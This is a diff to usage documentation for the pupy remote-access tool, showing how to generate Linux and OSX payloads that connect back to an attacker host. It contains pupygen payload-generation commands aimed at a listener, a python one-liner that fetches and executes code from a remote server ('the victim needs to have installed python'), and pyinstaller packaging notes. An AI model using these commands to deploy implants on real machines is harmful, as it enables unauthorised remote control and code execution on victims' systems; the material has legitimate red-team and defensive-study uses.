@@ -108,7 +108,7 @@ SCRIPTLETS = []
 
 ### On Linux & OSX
 There is multiple options.
-The first one is to use the already installed python installation on your target and package a pure python payload :
+The first one is generate a pure python payload and the victim needs to have installed python:
 ```
 $ ./pupygen.py -f py connect --transport ssl --host 192.168.1.1
 [+] generating payload ...
@@ -129,8 +129,14 @@ then execute follow the instructions. Your python one-liner should looks like :
 ```
 python -c 'import urllib;exec urllib.urlopen("http://X.X.X.X:8080/index").read()'
 ```
-For linux another option is to generate an ELF with -O linux -A x64
-The third option is to package a linux/OSX payload is to use pyinstaller to create a standalone binary. This method has the advantage to work even if there is no recent/compatible python version installed on the host. You may need the following hidden imports in your .spec file :
+
+For linux another option is to generate an ELF with
+```
+./pupygen.py -f client -O linux -A x64 (or ./pupygen.py -f client -O linux -A x64 connect --host 192.168.xxx.xxx:443 -t ssl)
+```
+but now it's failed, it will warning "[-] payload generation failed: Template not found (...\pupyx64.lin)"
+
+The third option is use pyinstaller to package a linux/OSX payload to create a standalone binary. This method has the advantage to work even if there is no recent/compatible python version installed on the host. You may need the following hidden imports in your .spec file :
 - rpyc
 - pycrypto
 - rsa
@@ -138,4 +144,3 @@ The third option is to package a linux/OSX payload is to use pyinstaller to crea
 - uuid
 - pty
 - tty
-
